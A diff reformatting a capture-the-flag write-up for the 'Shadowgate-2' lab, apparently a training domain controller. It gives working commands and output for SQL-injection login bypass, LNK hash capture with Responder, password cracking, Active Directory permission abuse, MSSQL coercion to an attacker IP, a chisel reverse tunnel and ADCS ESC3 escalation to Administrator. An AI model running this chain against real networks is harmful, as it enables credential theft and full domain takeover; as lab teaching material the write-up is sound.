@@ -1,4 +1,4 @@
-# HackSmarter Shadowgate 2 By Syntropy Security
+# Shadowgate-2
 
 ## Executive Summary
 
@@ -14,9 +14,9 @@ Shadowgate 2 is a Windows Server 2019 domain controller at `10.0.27.87` named `S
 
 The public website is a brochure for ShadowGate, while the internal `dev.shadowgate.local` portal provides authenticated file uploads that sync into a share on the domain controller. The domain contains a certificate template called `Shadowgate-EnrollmentAgent` with the Certificate Request Agent EKU, which becomes the final escalation path once I restore the account that can enroll in it.
 
-![Syntropy Sec Attack Chain of Shadowgate-2](./screenshots/Screenshot-2026-12-25-060122.png)
+![Syntropy Sec Attack Chain of Shadowgate-2](../.gitbook/assets/Screenshot-2026-12-25-060122.png)
 
-*Syntropy Sec Attack Chain of Shadowgate-2.*
+_Syntropy Sec Attack Chain of Shadowgate-2._
 
 ## Contents
 
@@ -40,7 +40,7 @@ rustscan -a 10.0.27.87 -- -sC -sV -Pn -oN recon/nmap.txt
 
 The scan returned 25 open TCP ports; the entries at or below 10000 are shown here:
 
-<pre>
+```
 PORT      STATE SERVICE       VERSION
 53/tcp    open  domain        Simple DNS Plus
 80/tcp    open  http          Microsoft IIS httpd 10.0
@@ -57,8 +57,8 @@ PORT      STATE SERVICE       VERSION
 3389/tcp  open  ms-wbt-server Microsoft Terminal Services
 5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
 9389/tcp  open  mc-nmf        .NET Message Framing
-<snipped>
-</pre>
+
+```
 
 The port set immediately identified a domain controller: DNS on 53, Kerberos on 88, LDAP and Global Catalog on 389, 3268, and 3269, SMB on 445, and the .NET message framing service on 9389. IIS 10.0 sat on port 80 with the title ShadowGate | Advanced Cyber Security Solutions and the risky TRACE method enabled.
 
@@ -75,19 +75,19 @@ echo '10.0.27.87 SG-DC01.shadowgate.local shadowgate.local dev.shadowgate.local'
 
 I opened `http://10.0.27.87` in a browser and found the public ShadowGate site.
 
-![ShadowGate homepage at http://10.0.27.87](./screenshots/01-Webpage.png)
+![ShadowGate homepage at http://10.0.27.87](../.gitbook/assets/01-Webpage.png)
 
-*Browser: the public ShadowGate site on IIS 10.0.*
+_Browser: the public ShadowGate site on IIS 10.0._
 
 The navigation linked to `/our-team.html`, which listed staff names and roles. I browsed the page and collected the names for a username list: Sam Hedges, Daniel Ramus, Ryan James, Mitch Ressek, Bogdan Radzik, Milo Weis, and Oscar Mazerath. Sam's card mentioned that he had moved on from the team and listed PKI management, CA administration, and Enrollment Agent as his areas, which lined up with the certificate authority I had seen in the scan.
 
-![Team page showing Sam Hedges, Daniel Ramus, and Ryan James with roles](./screenshots/02-Username-Enum-web.png)
+![Team page showing Sam Hedges, Daniel Ramus, and Ryan James with roles](../.gitbook/assets/02-Username-Enum-web.png)
 
-*Browser: the first row of staff cards gave me Sam Hedges, Daniel Ramus, and Ryan James.*
+_Browser: the first row of staff cards gave me Sam Hedges, Daniel Ramus, and Ryan James._
 
-![Team page showing Mitch Ressek, Bogdan Radzik, Milo Weis, and Oscar Mazerath](./screenshots/03-Username-Enum-Web.png)
+![Team page showing Mitch Ressek, Bogdan Radzik, Milo Weis, and Oscar Mazerath](../.gitbook/assets/03-Username-Enum-Web.png)
 
-*Browser: the second row gave me Mitch Ressek, Bogdan Radzik, Milo Weis, and Oscar Mazerath.*
+_Browser: the second row gave me Mitch Ressek, Bogdan Radzik, Milo Weis, and Oscar Mazerath._
 
 The names mapped to the candidate usernames in `loot/usernames.txt`: `mitch.r`, `milo.w`, `bogdan.r`, `oscar.m`, `sam.h`, `daniel.r`, and `ryan.j`. The public site itself was a static brochure with no login, so I looked for virtual hosts with Gobuster and the SecLists subdomain list.
 
@@ -99,9 +99,9 @@ Gobuster returned a single virtual host: `dev.shadowgate.local`.
 
 I opened `dev.shadowgate.local`. The page was a ShadowGate Dev Security Portal with a login form titled Dev File Upload Portal, fields for username and password, and a list of planned features that included a secure file upload system.
 
-![The dev.shadowgate.local Dev File Upload Portal login page](./screenshots/04-dev-portal-found-webpng.png)
+![The dev.shadowgate.local Dev File Upload Portal login page](../.gitbook/assets/04-dev-portal-found-webpng.png)
 
-*Browser: Gobuster found dev.shadowgate.local, which hosts the internal developer portal.*
+_Browser: Gobuster found dev.shadowgate.local, which hosts the internal developer portal._
 
 ## 2. SQL Injection Discovery
 
@@ -111,21 +111,21 @@ To avoid blind guessing, I first ran an automated scanner against the login form
 
 I placed the following payload in the username field, with any password in the password box:
 
-```text
+```
 admin' or 1=1-- -
 ```
 
 The username field with the payload is shown here:
 
-![Dev portal login form with admin' or 1=1-- - entered in the username field](./screenshots/05-SQli-login-web.png)
+![Dev portal login form with admin' or 1=1-- - entered in the username field](../.gitbook/assets/05-SQli-login-web.png)
 
-*Browser: the SQL injection payload in the username field of the dev portal login.*
+_Browser: the SQL injection payload in the username field of the dev portal login._
 
 Submitting the form bypassed the login check and returned a session as `mitch.r`, with the header showing `SG-DC01 Connection Active`. The authenticated page loaded at `/upload/upload.aspx`.
 
-![Authenticated dev portal showing mitch.r and the upload form](./screenshots/06-Dev-portal-login-success.png)
+![Authenticated dev portal showing mitch.r and the upload form](../.gitbook/assets/06-Dev-portal-login-success.png)
 
-*Browser: the SQL injection returned a session as mitch.r and exposed the upload form.*
+_Browser: the SQL injection returned a session as mitch.r and exposed the upload form._
 
 The authenticated header showed `mitch.r`. Matching that against the staff page name Mitch Ressek confirmed the `firstname.lastinitial` format. I generated `loot/usernames.txt` from the staff names and tried AS-REP roasting with:
 
@@ -141,9 +141,9 @@ The authenticated page was an upload form that accepted all formats up to 2GB. I
 
 Before sending anything malicious, I uploaded a harmless `flag.txt` through the form to confirm the write path. The page returned `Upload successful! File saved to: C:\dev\flag.txt`.
 
-![Upload form reporting Upload successful File saved to C:\dev\flag.txt](./screenshots/07-Uploading-generic-flagtxt-file.png)
+![Upload form reporting Upload successful File saved to C:\dev\flag.txt](../.gitbook/assets/07-Uploading-generic-flagtxt-file.png)
 
-*Browser: a test upload confirmed the portal wrote files to C:\dev and synced them to the domain controller.*
+_Browser: a test upload confirmed the portal wrote files to C:\dev and synced them to the domain controller._
 
 Because the portal accepted any file type, I used `hashgrab.py` to generate a set of hash-grabbing payloads. The script takes an attacker IP and an output name, so the invocation I used was:
 
@@ -159,10 +159,10 @@ The file used for the capture was `clickMe.lnk`. Inspecting its strings showed t
 strings -a 'LNK Files/clickMe.lnk'
 ```
 
-<pre>
+```
 \\10.200.150.159\X
 \\10.200.150.159\x\lnk_161.ico
-</pre>
+```
 
 When Windows resolved that icon or share path, it would authenticate over SMB to `10.200.150.159`. I started Responder on `tun0` to catch the NTLMv2 handshake.
 
@@ -172,24 +172,24 @@ sudo responder -I tun0 -wrv
 
 I selected `clickMe.lnk` in the portal while Responder was listening.
 
-![Upload form with clickMe.lnk selected while Responder is waiting](./screenshots/08-lnk-upload-responder-waiting.png)
+![Upload form with clickMe.lnk selected while Responder is waiting](../.gitbook/assets/08-lnk-upload-responder-waiting.png)
 
-*Browser: clickMe.lnk selected for upload while Responder listens on tun0.*
+_Browser: clickMe.lnk selected for upload while Responder listens on tun0._
 
 After I submitted the LNK, the portal synced it to `\\SG-DC01\dev$`, and a domain user opened it. Responder logged an SMB authentication from the domain controller as `SHADOWGATE\mitch.r`.
 
-<pre>
+```
 [SMB] NTLMv2-SSP Client   : 10.0.27.87
 [SMB] NTLMv2-SSP Username : SHADOWGATE\mitch.r
-</pre>
+```
 
-![Responder output showing an NTLMv2 hash from 10.0.27.87 for SHADOWGATE\mitch.r](./screenshots/09-Responder-Ntlmv2-hash-mitchr.png)
+![Responder output showing an NTLMv2 hash from 10.0.27.87 for SHADOWGATE\mitch.r](../.gitbook/assets/09-Responder-Ntlmv2-hash-mitchr.png)
 
-*Responder: the uploaded LNK produced an NTLMv2 hash for SHADOWGATE\mitch.r.*
+_Responder: the uploaded LNK produced an NTLMv2 hash for SHADOWGATE\mitch.r._
 
 I saved the captured hash to `loot/mitchr.hash` and ran Hashcat in mode 5600 against `rockyou.txt`. The password cracked to `snitch1993`.
 
-```text
+```
 $ hashcat -m 5600 loot/mitchr.hash /usr/share/wordlists/rockyou.txt
 $ hashcat -m 5600 loot/mitchr.hash --show
 ...:snitch1993
@@ -201,15 +201,15 @@ That gave me my first domain credential: `SHADOWGATE\mitch.r:snitch1993`.
 
 I first confirmed the cracked password worked against SMB.
 
-```text
+```
 $ nxc smb 10.0.27.87 -u mitch.r -p snitch1993 -d shadowgate.local
 SMB                      10.0.27.87      445    SG-DC01          [*] Windows 10 / Server 2019 Build 17763 x64 (name:SG-DC01) (domain:shadowgate.local) (signing:True) (SMBv1:None) (Null Auth:True)
 SMB                      10.0.27.87      445    SG-DC01          [+] shadowgate.local\mitch.r:snitch1993
 ```
 
-![NetExec SMB authentication as shadowgate.local\mitch.r with password snitch1993](./screenshots/12-nxc-mitchr-auth-success.png)
+![NetExec SMB authentication as shadowgate.local\mitch.r with password snitch1993](../.gitbook/assets/12-nxc-mitchr-auth-success.png)
 
-*NetExec: the cracked password for mitch.r authenticated successfully over SMB.*
+_NetExec: the cracked password for mitch.r authenticated successfully over SMB._
 
 I collected BloodHound data for the domain with the Python collector:
 
@@ -221,9 +221,9 @@ The collector produced the ZIP and JSON files under `bloodhound/` (`20261223T215
 
 I imported them and searched outward from `mitch.r`. The graph showed two outbound `ForceChangePassword` edges, one to `milo.w` and one to `ryan.j`. `ForceChangePassword` gives `mitch.r` the right to reset the target user's password without knowing the current one. I followed the `milo.w` edge because the `ryan.j` branch did not lead to the credential chain I had already seen on the staff page.
 
-![BloodHound graph showing mitch.r with ForceChangePassword edges to milo.w and ryan.j](./screenshots/10-Bloodhound-mitchr-outbound-controls.png)
+![BloodHound graph showing mitch.r with ForceChangePassword edges to milo.w and ryan.j](../.gitbook/assets/10-Bloodhound-mitchr-outbound-controls.png)
 
-*BloodHound: mitch.r held ForceChangePassword over both milo.w and ryan.j.*
+_BloodHound: mitch.r held ForceChangePassword over both milo.w and ryan.j._
 
 I reset `milo.w` from `mitch.r` with BloodyAD, setting the new password to `Syn7r0py!AD2026`.
 
@@ -231,13 +231,13 @@ I reset `milo.w` from `mitch.r` with BloodyAD, setting the new password to `Syn7
 bloodyad --host 10.0.27.87 -d shadowgate.local -u mitch.r -p snitch1993 set password milo.w Syn7r0py!AD2026
 ```
 
-<pre>
+```
 [+] Password changed successfully!
-</pre>
+```
 
-![BloodyAD set password milo.w output confirming Password changed successfully](./screenshots/13-bloodyad-milo-password-changed.png)
+![BloodyAD set password milo.w output confirming Password changed successfully](../.gitbook/assets/13-bloodyad-milo-password-changed.png)
 
-*BloodyAD: ForceChangePassword allowed a password reset for milo.w.*
+_BloodyAD: ForceChangePassword allowed a password reset for milo.w._
 
 BloodHound showed `milo.w` had a `WriteOwner` edge to `svc_mssql`. `WriteOwner` lets `milo.w` take ownership of the `svc_mssql` object, and ownership in turn made it possible to grant `milo.w` full control over that account. I made `milo.w` the owner first.
 
@@ -245,34 +245,34 @@ BloodHound showed `milo.w` had a `WriteOwner` edge to `svc_mssql`. `WriteOwner` 
 bloodyad --host 10.0.27.87 -d shadowgate.local -u milo.w -p Syn7r0py!AD2026 set owner svc_mssql milo.w
 ```
 
-<pre>
+```
 [+] Old owner S-1-5-21-2396436576-3267128377-3646372360-512 is now replaced by milo.w on svc_mssql
-</pre>
+```
 
-![BloodyAD set owner svc_mssql milo.w output showing the owner replacement](./screenshots/14-bloodyad-milo-owner-svc-mssql.png)
+![BloodyAD set owner svc\_mssql milo.w output showing the owner replacement](../.gitbook/assets/14-bloodyad-milo-owner-svc-mssql.png)
 
-*BloodyAD: milo.w became the owner of the svc_mssql account.*
+_BloodyAD: milo.w became the owner of the svc\_mssql account._
 
-![BloodHound graph showing milo.w with a WriteOwner edge to svc_mssql](./screenshots/11-BH-milo-writeowner-sqlsvc.png)
+![BloodHound graph showing milo.w with a WriteOwner edge to svc\_mssql](../.gitbook/assets/11-BH-milo-writeowner-sqlsvc.png)
 
-*BloodHound: milo.w had WriteOwner over svc_mssql.*
+_BloodHound: milo.w had WriteOwner over svc\_mssql._
 
 `GenericAll` grants `milo.w` full control of `svc_mssql`, which includes the right to reset its password. I added that permission, then reset the `svc_mssql` password to `Syn7r0py!AD2026`.
 
-```text
+```
 $ bloodyad --host 10.0.27.87 -d shadowgate.local -u milo.w -p Syn7r0py!AD2026 add genericAll svc_mssql milo.w
 $ bloodyad --host 10.0.27.87 -d shadowgate.local -u milo.w -p Syn7r0py!AD2026 set password svc_mssql Syn7r0py!AD2026
 [+] milo.w has now GenericAll on svc_mssql
 [+] Password changed successfully!
 ```
 
-![BloodyAD add genericAll svc_mssql milo.w output](./screenshots/15-bloodyad-milo-genericall-svc-mssql.png)
+![BloodyAD add genericAll svc\_mssql milo.w output](../.gitbook/assets/15-bloodyad-milo-genericall-svc-mssql.png)
 
-*BloodyAD: GenericAll was granted to milo.w on svc_mssql.*
+_BloodyAD: GenericAll was granted to milo.w on svc\_mssql._
 
-![BloodyAD set password svc_mssql output confirming Password changed successfully](./screenshots/16-bloodyad-svc-mssql-password-changed.png)
+![BloodyAD set password svc\_mssql output confirming Password changed successfully](../.gitbook/assets/16-bloodyad-svc-mssql-password-changed.png)
 
-*BloodyAD: GenericAll permitted a password reset for svc_mssql.*
+_BloodyAD: GenericAll permitted a password reset for svc\_mssql._
 
 I now had the credentials `shadowgate.local\svc_mssql:Syn7r0py!AD2026` and a service account that could log into MSSQL.
 
@@ -290,22 +290,22 @@ With the listener running, I authenticated to MSSQL as `svc_mssql` and used `xp_
 nxc mssql 10.0.27.87 -u svc_mssql -p 'Syn7r0py!AD2026' -d shadowgate.local -q "EXEC master..xp_dirtree '\\\\10.200.150.159\\shadow';"
 ```
 
-<pre>
+```
 MSSQL                    10.0.27.87      1433   SG-DC01          [*] Windows 10 / Server 2019 Build 17763 (name:SG-DC01) (domain:shadowgate.local) (EncryptionReq:False)
 MSSQL                    10.0.27.87      1433   SG-DC01          [+] shadowgate.local\svc_mssql:Syn7r0py!AD2026
-</pre>
+```
 
-![NetExec MSSQL command running xp_dirtree against the SMB listener as svc_mssql](./screenshots/17-mssql-xp-dirtree-capture-bogdan.png)
+![NetExec MSSQL command running xp\_dirtree against the SMB listener as svc\_mssql](../.gitbook/assets/17-mssql-xp-dirtree-capture-bogdan.png)
 
-*NetExec: svc_mssql authenticated to MSSQL and executed xp_dirtree against 10.200.150.159.*
+_NetExec: svc\_mssql authenticated to MSSQL and executed xp\_dirtree against 10.200.150.159._
 
 The SMB listener recorded an incoming connection from `10.0.27.87` and an NTLM authentication as `SHADOWGATE\bogdan.r`.
 
-<pre>
+```
 [*] Incoming connection (10.0.27.87,50540)
 [*] AUTHENTICATE_MESSAGE (SHADOWGATE\bogdan.r,SG-DC01)
 [*] User SG-DC01\bogdan.r authenticated successfully
-</pre>
+```
 
 I extracted the NetNTLMv2 response into `loot/bogdan.ntlmv2` and ran Hashcat in mode 5600 against `rockyou.txt`. The password cracked to `bogdan0126` at 66.52% progress.
 
@@ -313,7 +313,7 @@ I extracted the NetNTLMv2 response into `loot/bogdan.ntlmv2` and ran Hashcat in 
 sort -u <(grep -oE '[^:[:space:]]+::[^:]+:[0-9A-Fa-f]{16}:[0-9A-Fa-f]{32}:[0-9A-Fa-f]+' loot/bogdan-capture.log) > loot/bogdan.ntlmv2
 ```
 
-```text
+```
 $ hashcat -m 5600 loot/bogdan.ntlmv2 /usr/share/wordlists/rockyou.txt --force
 ...
 Status...........: Cracked
@@ -339,10 +339,10 @@ nxc winrm 10.0.27.87 -u bogdan.r -p bogdan0126 -d shadowgate.local -X "Get-ADUse
 nxc winrm 10.0.27.87 -u bogdan.r -p bogdan0126 -d shadowgate.local -X "Set-ADUser -Identity 'oscar.m' -Clear 'logonHours'"
 ```
 
-<pre>
+```
 WINRM                    10.0.27.87      5985   SG-DC01          [+] shadowgate.local\bogdan.r:bogdan0126 (Pwn3d!)
 WINRM                    10.0.27.87      5985   SG-DC01          [+] Executed command (shell type: powershell)
-</pre>
+```
 
 I reset the `oscar.m` password to `Syn7r0py!AD2026` as `bogdan.r`.
 
@@ -350,13 +350,13 @@ I reset the `oscar.m` password to `Syn7r0py!AD2026` as `bogdan.r`.
 bloodyad --host 10.0.27.87 -d shadowgate.local -u bogdan.r -p bogdan0126 set password oscar.m Syn7r0py!AD2026
 ```
 
-<pre>
+```
 [+] Password changed successfully!
-</pre>
+```
 
-![BloodyAD set password oscar.m output confirming Password changed successfully](./screenshots/20-bloodyad-oscar-password-changed.png)
+![BloodyAD set password oscar.m output confirming Password changed successfully](../.gitbook/assets/20-bloodyad-oscar-password-changed.png)
 
-*BloodyAD: bogdan.r reset the oscar.m password.*
+_BloodyAD: bogdan.r reset the oscar.m password._
 
 With `logonHours` cleared and the password known, I authenticated over WinRM as `oscar.m` and read `C:\Users\oscar.m\Desktop\user.txt`.
 
@@ -364,14 +364,14 @@ With `logonHours` cleared and the password known, I authenticated over WinRM as 
 nxc winrm 10.0.27.87 -u oscar.m -p 'Syn7r0py!AD2026' -d shadowgate.local -x "type C:\Users\oscar.m\Desktop\user.txt"
 ```
 
-<pre>
+```
 WINRM                    10.0.27.87      5985   SG-DC01          [+] shadowgate.local\oscar.m:Syn7r0py!AD2026 (Pwn3d!)
-WINRM                    10.0.27.87      5985   SG-DC01          <USER_FLAG_REDACTED>
-</pre>
+WINRM                    10.0.27.87      5985   SG-DC01          
+```
 
-![NetExec WinRM session as oscar.m returning the user.txt flag](./screenshots/21-winrm-oscar-user-flag.png)
+![NetExec WinRM session as oscar.m returning the user.txt flag](../.gitbook/assets/21-winrm-oscar-user-flag.png)
 
-*NetExec: the oscar.m WinRM session returned user.txt.*
+_NetExec: the oscar.m WinRM session returned user.txt._
 
 The user flag was `<USER_FLAG_REDACTED>`.
 
@@ -389,13 +389,13 @@ I restored `sam.h` with BloodyAD.
 bloodyad --host 10.0.27.87 -d shadowgate.local -u oscar.m -p Syn7r0py!AD2026 set restore sam.h
 ```
 
-<pre>
+```
 [+] sam.h has been restored successfully under CN=sam.h,CN=Users,DC=shadowgate,DC=local
-</pre>
+```
 
-![BloodyAD set restore sam.h output showing the account restored under CN=sam.h,CN=Users,DC=shadowgate,DC=local](./screenshots/22-bloodyad-restore-samh.png)
+![BloodyAD set restore sam.h output showing the account restored under CN=sam.h,CN=Users,DC=shadowgate,DC=local](../.gitbook/assets/22-bloodyad-restore-samh.png)
 
-*BloodyAD: sam.h was restored from the AD Recycle Bin.*
+_BloodyAD: sam.h was restored from the AD Recycle Bin._
 
 The restored account had no usable password, so I reset it to `Syn7r0py!AD2026` as `oscar.m`.
 
@@ -403,13 +403,13 @@ The restored account had no usable password, so I reset it to `Syn7r0py!AD2026` 
 bloodyad --host 10.0.27.87 -d shadowgate.local -u oscar.m -p Syn7r0py!AD2026 set password sam.h Syn7r0py!AD2026
 ```
 
-<pre>
+```
 [+] Password changed successfully!
-</pre>
+```
 
-![BloodyAD set password sam.h output confirming Password changed successfully](./screenshots/23-bloodyad-samh-password-changed.png)
+![BloodyAD set password sam.h output confirming Password changed successfully](../.gitbook/assets/23-bloodyad-samh-password-changed.png)
 
-*BloodyAD: the restored sam.h account was given a known password.*
+_BloodyAD: the restored sam.h account was given a known password._
 
 That gave me `SHADOWGATE\sam.h:Syn7r0py!AD2026`, the account with enrollment rights on the certificate template I needed.
 
@@ -429,14 +429,14 @@ The SMB share from the MSSQL step was still running and serving the `loot` direc
 nxc winrm 10.0.27.87 -u oscar.m -p 'Syn7r0py!AD2026' -d shadowgate.local -X 'Copy-Item -Path "\\10.200.150.159\shadow\chisel.exe" -Destination "C:\Windows\Temp\chisel.exe" -Force'
 ```
 
-<pre>
+```
 WINRM                    10.0.27.87      5985   SG-DC01          [+] shadowgate.local\oscar.m:Syn7r0py!AD2026 (Pwn3d!)
 WINRM                    10.0.27.87      5985   SG-DC01          [+] Executed command (shell type: powershell)
-</pre>
+```
 
-![NetExec WinRM command copying chisel.exe from the SMB share to C:\Windows\Temp on the target](./screenshots/24-chisel-stage-target.png)
+![NetExec WinRM command copying chisel.exe from the SMB share to C:\Windows\Temp on the target](../.gitbook/assets/24-chisel-stage-target.png)
 
-*NetExec: chisel.exe was copied from the SMB share to C:\Windows\Temp\chisel.exe.*
+_NetExec: chisel.exe was copied from the SMB share to C:\Windows\Temp\chisel.exe._
 
 I started the Chisel server on my Kali host with reverse tunnelling enabled on port 443, then launched the client on the domain controller with `R:socks`.
 
@@ -450,12 +450,12 @@ nxc winrm 10.0.27.87 -u oscar.m -p 'Syn7r0py!AD2026' -d shadowgate.local -X "Sta
 
 The server log confirmed that the reverse tunnel came up and exposed a SOCKS listener on `127.0.0.1:1080`.
 
-<pre>
+```
 2026/12/23 23:14:26 server: Reverse tunnelling enabled
 2026/12/23 23:14:26 server: Listening on http://0.0.0.0:443
 2026/12/23 23:14:58 server: session#2: Open (user=- addr=10.0.27.87:50575 remotes=R:127.0.0.1:1080:socks)
 2026/12/23 23:14:58 server: session#2: tun: proxy#R:127.0.0.1:1080=>socks: Listening
-</pre>
+```
 
 `proxychains4` needs a config that points at the SOCKS listener. Rather than modify `/etc/proxychains4.conf`, I created a local `proxychains.conf` in the working directory with `socks5 127.0.0.1 1080`. Readers can use the same local-file approach with `-f $PWD/proxychains.conf`, or edit `/etc/proxychains4.conf` or their own config instead. I then confirmed that port 1080 was listening.
 
@@ -469,14 +469,14 @@ EOF
 ss -ltnp 'sport = :1080'
 ```
 
-<pre>
+```
 State  Recv-Q Send-Q Local Address:Port Peer Address:PortProcess
 LISTEN 0      4096       127.0.0.1:1080      0.0.0.0:*    users:(("chisel",pid=87159,fd=7))
-</pre>
+```
 
-![ss output showing chisel listening on 127.0.0.1:1080 alongside proxychains config and chisel server log](./screenshots/25-chisel-reverse-socks-1080.png)
+![ss output showing chisel listening on 127.0.0.1:1080 alongside proxychains config and chisel server log](../.gitbook/assets/25-chisel-reverse-socks-1080.png)
 
-*Terminal: chisel exposed a reverse SOCKS proxy on 127.0.0.1:1080 and the proxychains config pointed at it.*
+_Terminal: chisel exposed a reverse SOCKS proxy on 127.0.0.1:1080 and the proxychains config pointed at it._
 
 With the tunnel running, I enumerated ADCS as `sam.h` over LDAP. The `-ldap-scheme ldap` flag tells Certipy to use plain LDAP on port 389 instead of LDAPS, which avoided certificate and transport issues on this host.
 
@@ -488,7 +488,7 @@ The same output also showed an ESC7 `ManageCA` permission for `sam.h`, but ESC3 
 certipy-ad find -u sam.h@shadowgate.local -p 'Syn7r0py!AD2026' -dc-ip 10.0.27.87 -dc-host SG-DC01.shadowgate.local -ldap-scheme ldap -vulnerable -stdout
 ```
 
-<pre>
+```
 Certificate Authorities
     CA Name                             : Shadowgate-CA
     DNS Name                            : SG-DC01.shadowgate.local
@@ -502,11 +502,11 @@ Certificate Templates
     [+] User Enrollable Principals      : SHADOWGATE.LOCAL\sam.h
     [!] Vulnerabilities
       ESC3                              : Template has Certificate Request Agent EKU set.
-</pre>
+```
 
-![Certipy find output showing Shadowgate-CA and the Shadowgate-EnrollmentAgent template flagged ESC3](./screenshots/26-certipy-find-esc3-enrollment-agent.png)
+![Certipy find output showing Shadowgate-CA and the Shadowgate-EnrollmentAgent template flagged ESC3](../.gitbook/assets/26-certipy-find-esc3-enrollment-agent.png)
 
-*Certipy: the Shadowgate-EnrollmentAgent template was vulnerable to ESC3 and enrollable by sam.h.*
+_Certipy: the Shadowgate-EnrollmentAgent template was vulnerable to ESC3 and enrollable by sam.h._
 
 This is the classic ESC3 pattern. Any time you see ESC3, follow these three steps:
 
@@ -522,18 +522,18 @@ Step 1 was to request an enrollment-agent certificate for `sam.h` from the vulne
 proxychains4 -f $PWD/proxychains.conf certipy-ad req -u sam.h@shadowgate.local -p 'Syn7r0py!AD2026' -dc-ip 10.0.27.87 -dc-host SG-DC01.shadowgate.local -ca 'Shadowgate-CA' -template 'Shadowgate-EnrollmentAgent' -ldap-scheme ldap -dynamic-endpoint
 ```
 
-<pre>
+```
 [*] Request ID is 6
 [*] Successfully requested certificate
 [*] Got certificate with UPN 'sam.h@shadowgate.local'
 [*] Certificate object SID is 'S-1-5-21-2396436576-3267128377-3646372360-1114'
 [*] Saving certificate and private key to 'sam.h.pfx'
 [*] Wrote certificate and private key to 'sam.h.pfx'
-</pre>
+```
 
-![Proxied Certipy request for the Shadowgate-EnrollmentAgent template saving sam.h.pfx](./screenshots/27-certipy-esc3-enroll-agent-cert.png)
+![Proxied Certipy request for the Shadowgate-EnrollmentAgent template saving sam.h.pfx](../.gitbook/assets/27-certipy-esc3-enroll-agent-cert.png)
 
-*Certipy: the proxied request returned the enrollment-agent certificate as sam.h.pfx.*
+_Certipy: the proxied request returned the enrollment-agent certificate as sam.h.pfx._
 
 Step 2 was to use `sam.h.pfx` with `-on-behalf-of` to request a certificate for `SHADOWGATE\Administrator` from the `User` template:
 
@@ -541,18 +541,18 @@ Step 2 was to use `sam.h.pfx` with `-on-behalf-of` to request a certificate for 
 proxychains4 -f $PWD/proxychains.conf certipy-ad req -u sam.h@shadowgate.local -p 'Syn7r0py!AD2026' -dc-ip 10.0.27.87 -dc-host SG-DC01.shadowgate.local -ca 'Shadowgate-CA' -template 'User' -pfx sam.h.pfx -on-behalf-of 'SHADOWGATE\Administrator' -ldap-scheme ldap -dynamic-endpoint
 ```
 
-<pre>
+```
 [*] Request ID is 7
 [*] Successfully requested certificate
 [*] Got certificate with UPN 'Administrator@shadowgate.local'
 [*] Certificate object SID is 'S-1-5-21-2396436576-3267128377-3646372360-500'
 [*] Saving certificate and private key to 'administrator.pfx'
 [*] Wrote certificate and private key to 'administrator.pfx'
-</pre>
+```
 
-![Proxied Certipy request on behalf of SHADOWGATE\Administrator saving administrator.pfx](./screenshots/28-certipy-on-behalf-of-administrator.png)
+![Proxied Certipy request on behalf of SHADOWGATE\Administrator saving administrator.pfx](../.gitbook/assets/28-certipy-on-behalf-of-administrator.png)
 
-*Certipy: ESC3 on-behalf-of enrollment returned a certificate with the Administrator SID as administrator.pfx.*
+_Certipy: ESC3 on-behalf-of enrollment returned a certificate with the Administrator SID as administrator.pfx._
 
 With `administrator.pfx` written to disk, I was ready for Step 3: authenticate with the certificate. I no longer needed the SOCKS proxy for the remaining steps because the LDAP and WinRM ports were directly reachable.
 
@@ -564,9 +564,9 @@ I tried to convert the certificate into a Kerberos ticket first with Certipy's d
 certipy-ad auth -pfx administrator.pfx -dc-ip 10.0.27.87
 ```
 
-<pre>
+```
 KDC_ERR_PADATA_TYPE_NOSUPP
-</pre>
+```
 
 `KDC_ERR_PADATA_TYPE_NOSUPP` means the domain controller does not support PKINIT pre-authentication, so certificate-based Kerberos authentication fails. In plain terms, Kerberos would not accept the certificate as a smart-card logon, even though the certificate itself was valid.
 
@@ -579,7 +579,7 @@ printf 'change_password Administrator Syn7r0py!AD2026\nquit\n' > certipy-ldap.tx
 certipy-ad auth -pfx administrator.pfx -dc-ip 10.0.27.87 -ldap-shell -ldap-scheme ldap < certipy-ldap.txt
 ```
 
-<pre>
+```
 [*] Certificate identities:
 [*]     SAN UPN: 'Administrator@shadowgate.local'
 [*]     Security Extension SID: 'S-1-5-21-2396436576-3267128377-3646372360-500'
@@ -588,11 +588,11 @@ certipy-ad auth -pfx administrator.pfx -dc-ip 10.0.27.87 -ldap-shell -ldap-schem
 # Got User DN: CN=Administrator,CN=Users,DC=shadowgate,DC=local
 Attempting to set new password of: Syn7r0py!AD2026
 Password changed successfully!
-</pre>
+```
 
-![Certipy LDAP shell authenticating with administrator.pfx and changing the Administrator password](./screenshots/29-certipy-ldap-shell-admin-password.png)
+![Certipy LDAP shell authenticating with administrator.pfx and changing the Administrator password](../.gitbook/assets/29-certipy-ldap-shell-admin-password.png)
 
-*Certipy: the LDAP shell authenticated with the forged certificate and reset the Administrator password.*
+_Certipy: the LDAP shell authenticated with the forged certificate and reset the Administrator password._
 
 I authenticated to WinRM as `Administrator` with the new password and read `C:\Users\Administrator\Desktop\root.txt`.
 
@@ -600,14 +600,14 @@ I authenticated to WinRM as `Administrator` with the new password and read `C:\U
 nxc winrm 10.0.27.87 -u Administrator -p 'Syn7r0py!AD2026' -d shadowgate.local -x "type C:\Users\Administrator\Desktop\root.txt"
 ```
 
-<pre>
+```
 WINRM                    10.0.27.87      5985   SG-DC01          [+] shadowgate.local\Administrator:Syn7r0py!AD2026 (Pwn3d!)
-WINRM                    10.0.27.87      5985   SG-DC01          <ROOT_FLAG_REDACTED>
-</pre>
+WINRM                    10.0.27.87      5985   SG-DC01          
+```
 
-![NetExec WinRM session as Administrator returning the root.txt flag](./screenshots/30-winrm-admin-root-flag.png)
+![NetExec WinRM session as Administrator returning the root.txt flag](../.gitbook/assets/30-winrm-admin-root-flag.png)
 
-*NetExec: the Administrator WinRM session returned root.txt.*
+_NetExec: the Administrator WinRM session returned root.txt._
 
 The root flag was `<ROOT_FLAG_REDACTED>`. For a final verification I read both flags again with their respective accounts.
 
@@ -616,13 +616,13 @@ nxc winrm 10.0.27.87 -u oscar.m -p 'Syn7r0py!AD2026' -d shadowgate.local -x "typ
 nxc winrm 10.0.27.87 -u Administrator -p 'Syn7r0py!AD2026' -d shadowgate.local -x "type C:\Users\Administrator\Desktop\root.txt"
 ```
 
-<pre>
-user.txt: <USER_FLAG_REDACTED>
-root.txt: <ROOT_FLAG_REDACTED>
-</pre>
+```
+user.txt: 
+root.txt: 
+```
 
-![Final verification showing the user.txt flag read as oscar.m and the root.txt flag read as Administrator](./screenshots/31-final-user-and-root-flags.png)
+![Final verification showing the user.txt flag read as oscar.m and the root.txt flag read as Administrator](../.gitbook/assets/31-final-user-and-root-flags.png)
 
-*Final verification: user.txt read as oscar.m and root.txt read as Administrator.*
